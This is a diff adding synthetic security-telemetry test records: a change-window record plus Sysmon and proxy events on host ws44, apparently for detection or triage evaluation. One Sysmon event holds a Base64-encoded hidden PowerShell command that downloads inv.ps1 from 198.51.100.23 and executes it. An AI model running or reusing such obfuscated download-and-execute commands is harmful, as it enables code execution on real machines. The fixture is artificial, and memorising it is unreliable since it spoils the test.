+     "event_uid": "v3draft05_change_window_public_download:1",
+     "dataset": "v3draft05_change_window_public_download",
+     "record_ref": "v3draft05_change_window_public_download.jsonl#1",
+     "timestamp": "2026-03-21T15:00:00Z",
+     "provider": "ITSM",
+     "category": "change_record",
+     "metadata": {
+      "change_id": "CHG-2335",
+      "status": "approved",
+      "window_start": "2026-03-22T09:00:00Z",
+      "window_end": "2026-03-22T13:00:00Z",
+      "scope_hosts": [
+       "ws44"
+      ],
+      "mechanism": "ConfigMgr",
+      "mechanism_images": [
+       "ccmexec.exe"
+      ],
+      "description": "ConfigMgr inventory script rollout",
+      "field_provenance": {
+       "change_id": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "status": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "window_start": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "window_end": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "scope_hosts": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "mechanism": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "mechanism_images": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "description": "synthetic_schema: AEGIS change-record schema (not a product format)"
+      }
+     }
+    },
+    {
+     "event_uid": "v3draft05_change_window_public_download:2",
+     "dataset": "v3draft05_change_window_public_download",
+     "record_ref": "v3draft05_change_window_public_download.jsonl#2",
+     "timestamp": "2026-03-22T10:21:07Z",
+     "event_id": 1,
+     "hostname": "ws44",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 6602,
+     "parent_process": "C:\\Windows\\CCM\\CcmExec.exe",
+     "parent_process_id": 2210,
+     "command_line": "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand KABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAEYAaQBsAGUAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADIAMwAvAGkAbgB2AC4AcABzADEAJwAsACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABpAG4AdgAuAHAAcwAxACcAKQA7ACAAJgAgACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABpAG4AdgAuAHAAcwAxACcA",
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "process_creation",
+     "metadata": {
+      "EventRecordID": 990411,
+      "ProcessGuid": "{3e7d2b90-88c1-65fd-7d02-000000003f00}",
+      "IntegrityLevel": "System"
+     }
+    },
+    {
+     "event_uid": "v3draft05_change_window_public_download:3",
+     "dataset": "v3draft05_change_window_public_download",
+     "record_ref": "v3draft05_change_window_public_download.jsonl#3",
+     "timestamp": "2026-03-22T10:21:09Z",
+     "event_id": 3,
+     "hostname": "ws44",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 6602,
+     "source_ip": "10.30.4.44",
+     "dest_ip": "198.51.100.23",
+     "dest_port": 80,
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "network_connection",
+     "metadata": {
+      "EventRecordID": 990412,
+      "ProcessGuid": "{3e7d2b90-88c1-65fd-7d02-000000003f00}"
+     }
+    },
+    {
+     "event_uid": "v3draft05_change_window_public_download:4",
+     "dataset": "v3draft05_change_window_public_download",
+     "record_ref": "v3draft05_change_window_public_download.jsonl#4",
+     "timestamp": "2026-03-22T10:21:09Z",
+     "source_ip": "10.30.4.44",
+     "dest_ip": "198.51.100.23",
+     "dest_port": 80,
+     "provider": "WebProxy",
+     "category": "proxy_http",
+     "metadata": {
+      "source_record_id": "pxy-20260322-0004411",
+      "proxy_mode": "transparent",
+      "method": "GET",
+      "url": "http://198.51.100.23/inv.ps1",
+      "status": 200,
+      "bytes_received": 4812,
+      "content_type": "text/plain"
+     }
+    },
+    {
+     "event_uid": "v3draft05_change_window_public_download:5",
+     "dataset": "v3draft05_change_window_public_download",
+     "record_ref": "v3draft05_change_window_public_download.jsonl#5",
+     "timestamp": "2026-03-22T10:21:10Z",
+     "event_id": 11,
+     "hostname": "ws44",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 6602,
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "file_creation",
+     "metadata": {
+      "EventRecordID": 990413,
+      "ProcessGuid": "{3e7d2b90-88c1-65fd-7d02-000000003f00}",
+      "TargetFilename": "C:\\Users\\Public\\inv.ps1"
+     }
+    }
+   ],
+   "content_sha256": "1a461e59e3e92e2aac61f6866efea471052e733a4634aeefe2a6aab4ba2abadb"
+  }
+ ]
+}
